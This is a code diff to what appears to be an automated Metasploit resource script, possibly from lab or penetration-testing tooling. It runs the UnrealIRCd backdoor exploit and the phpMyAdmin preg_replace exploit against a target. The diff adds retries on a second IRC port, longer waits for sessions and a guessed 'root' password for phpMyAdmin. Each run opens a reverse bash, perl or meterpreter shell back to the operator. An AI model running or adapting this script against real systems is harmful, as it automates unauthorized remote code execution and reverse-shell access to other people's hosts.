@@ -30,12 +30,17 @@ use exploit/unix/irc/unreal_ircd_3281_backdoor
 set RPORT 6697
 set PAYLOAD cmd/unix/reverse_bash
 run
-sleep 25
+sleep 45
 sessions -l
 set PAYLOAD cmd/unix/reverse_perl
 set LPORT 4455
 run
-sleep 25
+sleep 45
+sessions -l
+set RPORT 6667
+set LPORT 4465
+run
+sleep 45
 sessions -l
 exit -y
 RC
@@ -89,8 +94,13 @@ use exploit/multi/http/phpmyadmin_preg_replace
 set RPORT 80
 set TARGETURI /phpmyadmin/
 set USERNAME root
-set PASSWORD ""
+set PASSWORD "root"
 set PAYLOAD php/meterpreter/reverse_tcp
+run
+sleep 30
+sessions -l
+set PASSWORD ""
+set LPORT 4458
 run
 sleep 30
 sessions -l
